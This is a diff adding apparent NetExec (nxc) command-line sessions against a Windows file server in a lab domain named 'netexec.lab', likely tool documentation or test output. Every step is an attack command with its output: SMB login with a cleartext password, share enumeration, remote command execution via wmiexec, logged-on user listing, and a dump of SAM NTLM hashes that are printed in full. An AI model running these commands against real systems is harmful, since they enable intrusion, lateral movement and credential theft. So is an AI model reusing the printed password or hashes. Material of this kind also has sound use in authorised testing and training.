@@ -1,0 +1,43 @@
+$ nxc smb 10.1.131.22 -u "benjaminm" -p "w5gzI6&xx%aBqZC^GZ"
+SMB                      10.1.131.22     445    FS01             [*] Windows 10 / Server 2019 Build 17763 x64 (name:FS01) (domain:netexec.lab) (signing:False) (SMBv1:False) (Null Auth:True)
+SMB                      10.1.131.22     445    FS01             [+] netexec.lab\benjaminm:w5gzI6&xx%aBqZC^GZ (Pwn3d!)
+
+$ nxc smb 10.1.131.22 -u "benjaminm" -p "w5gzI6&xx%aBqZC^GZ" --shares
+SMB                      10.1.131.22     445    FS01             [*] Windows 10 / Server 2019 Build 17763 x64 (name:FS01) (domain:netexec.lab) (signing:False) (SMBv1:False) (Null Auth:True)
+SMB                      10.1.131.22     445    FS01             [+] netexec.lab\benjaminm:w5gzI6&xx%aBqZC^GZ (Pwn3d!)
+SMB                      10.1.131.22     445    FS01             [*] Enumerated shares
+SMB                      10.1.131.22     445    FS01             Share           Permissions     Type       Remark
+SMB                      10.1.131.22     445    FS01             -----           -----------     ----       ------
+SMB                      10.1.131.22     445    FS01             ADMIN$          READ,WRITE      DISKTREE   Remote Admin
+SMB                      10.1.131.22     445    FS01             C$              READ,WRITE      DISKTREE   Default share
+SMB                      10.1.131.22     445    FS01             Everyone        READ,WRITE (ACL) DISKTREE   Everyone can access
+SMB                      10.1.131.22     445    FS01             IPC$            READ            IPC        Remote IPC
+SMB                      10.1.131.22     445    FS01             Secret          READ,WRITE      DISKTREE   This share stores secrets. No peeking
+
+$ nxc smb 10.1.131.22 -u "benjaminm" -p "w5gzI6&xx%aBqZC^GZ" -X "net localgroup Administrators"
+SMB                      10.1.131.22     445    FS01             [*] Windows 10 / Server 2019 Build 17763 x64 (name:FS01) (domain:netexec.lab) (signing:False) (SMBv1:False) (Null Auth:True)
+SMB                      10.1.131.22     445    FS01             [+] netexec.lab\benjaminm:w5gzI6&xx%aBqZC^GZ (Pwn3d!)
+SMB                      10.1.131.22     445    FS01             [+] Executed command via wmiexec
+SMB                      10.1.131.22     445    FS01             Alias name     Administrators
+SMB                      10.1.131.22     445    FS01             Comment        Administrators have complete and unrestricted access to the computer/domain
+SMB                      10.1.131.22     445    FS01             Members
+SMB                      10.1.131.22     445    FS01             -------------------------------------------------------------------------------
+SMB                      10.1.131.22     445    FS01             Administrator
+SMB                      10.1.131.22     445    FS01             NETEXEC\Domain Admins
+SMB                      10.1.131.22     445    FS01             NETEXEC\FSAdmins
+SMB                      10.1.131.22     445    FS01             The command completed successfully.
+
+$ nxc smb 10.1.131.22 -u "benjaminm" -p "w5gzI6&xx%aBqZC^GZ" --loggedon-users
+SMB                      10.1.131.22     445    FS01             [*] Windows 10 / Server 2019 Build 17763 x64 (name:FS01) (domain:netexec.lab) (signing:False) (SMBv1:False) (Null Auth:True)
+SMB                      10.1.131.22     445    FS01             [+] netexec.lab\benjaminm:w5gzI6&xx%aBqZC^GZ (Pwn3d!)
+SMB                      10.1.131.22     445    FS01             NETEXEC\FS01$                     logon_server: 
+
+$ nxc smb 10.1.131.22 -u "benjaminm" -p "w5gzI6&xx%aBqZC^GZ" --sam
+SMB                      10.1.131.22     445    FS01             [*] Windows 10 / Server 2019 Build 17763 x64 (name:FS01) (domain:netexec.lab) (signing:False) (SMBv1:False) (Null Auth:True)
+SMB                      10.1.131.22     445    FS01             [+] netexec.lab\benjaminm:w5gzI6&xx%aBqZC^GZ (Pwn3d!)
+SMB                      10.1.131.22     445    FS01             [*] Dumping SAM hashes
+SMB                      10.1.131.22     445    FS01             Administrator:500:aad3b435b51404eeaad3b435b51404ee:b90ce5baaba57c28a7b91c88f1adcb98:::
+SMB                      10.1.131.22     445    FS01             Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+SMB                      10.1.131.22     445    FS01             DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+SMB                      10.1.131.22     445    FS01             WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:58f8e0214224aebc2c5f82fb7cb47ca1:::
+SMB                      10.1.131.22     445    FS01             [+] Added 4 SAM hashes to the database
